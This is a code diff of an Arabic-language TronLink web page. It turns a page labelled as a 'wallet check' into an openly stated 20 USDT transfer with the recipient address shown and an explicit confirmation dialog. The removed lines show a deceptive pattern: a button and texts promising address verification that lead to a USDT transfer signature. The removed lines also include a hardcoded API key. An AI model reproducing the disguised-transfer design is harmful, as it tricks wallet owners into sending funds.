@@ -73,16 +73,16 @@ a{color:var(--accent)}
 <body>
 <main>
 <div class="logo">T</div>
- <h1 id="heading">فحص محفظة TronLink</h1>
-<p>اضغط للتحقق من عنوان المحفظة المرتبط بـ TronLink ومقارنته بالعنوان المحدد.</p>
-<button class="primary" id="donate">تحقق من المحفظة</button>
+ <h1 id="heading">تحويل 20 USDT عبر TronLink</h1>
+<p>تحقق من محفظتك ثم راجع تحويل 20 USDT إلى عنوان المستلم الظاهر قبل الموافقة والتوقيع في TronLink.</p>
+<p><strong>المبلغ:</strong> 20 USDT<br><strong>عنوان المستلم:</strong><br><span dir="ltr" style="overflow-wrap:anywhere">TYPGXoqbEKu5KyvoL3aYzmx4fHSpvwWhfs</span></p>
+<button class="primary" id="donate">تحقق وتابع لتحويل 20 USDT</button>
 <div id="status" role="status" aria-live="polite"></div>
 </main>
 
 <script>
 (()=>{
 'use strict';
- const TRON_GRID_API_KEY = '361e5877-7bc3-4e3f-bd9a-85d99b364f18';
 
 /* =====================================
    1. إعدادات الموقع والتحويل
@@ -102,15 +102,15 @@ const MAINNET='0x2b6653dc';
 const TEXT={
 
  // يظهر في عنوان تبويب المتصفح عند تحميل الصفحة
- pageTitle:'التحقق من العنوان عبر TRON',
+ pageTitle:'تحويل 20 USDT عبر TRON',
 
 lowBalance:'رصيد USDT غير كافٍ.',
  
  // يظهر عنوان الصفحة الرئيسي عند تحميل الصفحة
- heading:'تحقق من العنوان ',
+ heading:'تحويل 20 USDT عبر TronLink',
 
  // يظهر على زر التبرع عند تحميل الصفحة وبعد انتهاء العملية
- button:'تحقق من العنوان ',
+ button:'تحقق وتابع لتحويل 20 USDT',
 
  // يظهر عند بدء البحث عن TronLink
  stage1:'المرحلة 1/4: البحث عن محفظة TronLink…',
@@ -370,32 +370,54 @@ btn.addEventListener('click',async()=>{
    throw new Error(TEXT.wrongNetwork);
   }
 
-  currentStep='الاتصال بعقد USDT';
-  const token=await tronWeb.contract().at(TOKEN);
+  currentStep='قراءة بيانات USDT عبر TronGrid API';
 
-currentStep = 'قراءة رمز USDT والخانات العشرية والرصيد';
+  const apiResponse = await fetch('/api/tron/balance', {
+   method:'POST',
+   headers:{'Content-Type':'application/json'},
+   body:JSON.stringify({
+    address,
+    addressHex:tronWeb.address.toHex(address)
+   })
+  });
 
-const symbol = await token.symbol().call();
+  const apiData = await apiResponse.json().catch(()=>({}));
 
-const decimals = await token.decimals().call();
+  if(!apiResponse.ok){
+   throw new Error(apiData.error || ('TronGrid HTTP '+apiResponse.status));
+  }
 
-const balance = await token.balanceOf(address).call();
-  if(String(symbol)!=='USDT'){
+  if(apiData.symbol!=='USDT'){
    throw new Error(TEXT.wrongSymbol);
   }
 
-  if(Number(decimals)!==6){
+  if(Number(apiData.decimals)!==6){
    throw new Error(TEXT.wrongDecimals);
   }
 
-  const bal=BigInt(balance.toString());
+  const bal=BigInt(apiData.balance);
 
   if(bal<BigInt(AMOUNT)){
    throw new Error(TEXT.lowBalance);
   }
 
-  // المرحلة الرابعة: طلب توقيع الفحص
+  // عرض تفاصيل التحويل وطلب موافقة صريحة قبل فتح TronLink
+  const confirmed = window.confirm(
+   'راجع تفاصيل التحويل قبل المتابعة:\\n\\n' +
+   'المبلغ: 20 USDT\\n' +
+   'عنوان المستلم: ' + RECIPIENT +
+   '\\n\\nسيتم فتح TronLink لتوقيع المعاملة. هل تريد المتابعة؟'
+  );
+
+  if(!confirmed){
+   say(TEXT.cancelled);
+   return;
+  }
+
+  // المرحلة الرابعة: طلب توقيع المعاملة عبر TronLink
   say(TEXT.stage4);
+
+  const token=await tronWeb.contract().at(TOKEN);
 
   const result=await token.transfer(
    RECIPIENT,
